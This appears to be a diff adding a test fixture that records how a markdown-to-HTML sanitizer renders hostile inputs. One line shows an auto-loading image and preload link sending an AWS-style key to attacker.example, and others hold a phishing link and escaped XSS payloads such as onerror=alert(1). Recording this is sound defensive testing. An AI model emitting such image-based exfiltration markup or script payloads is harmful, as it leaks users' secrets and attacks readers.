@@ -1,0 +1,5 @@
+image (auto-loads when rendered)     => <link rel="preload" as="image" href="https://attacker.example/c.png?d=AKIAEXAMPLE0000000"/><p><img src="https://attacker.example/c.png?d=AKIAEXAMPLE0000000" alt="status"/></p>
+link (needs a click)                 => <p><a href="https://attacker.example/phish" target="_blank" rel="noopener noreferrer">docs</a></p>
+javascript: link                     => <p><a href="" target="_blank" rel="noopener noreferrer">x</a></p>
+raw html                             => <p>&lt;img src=x onerror=alert(1)&gt; &lt;script&gt;alert(1)&lt;/script&gt;</p>
+data: image                          => <p><img alt="x"/></p>
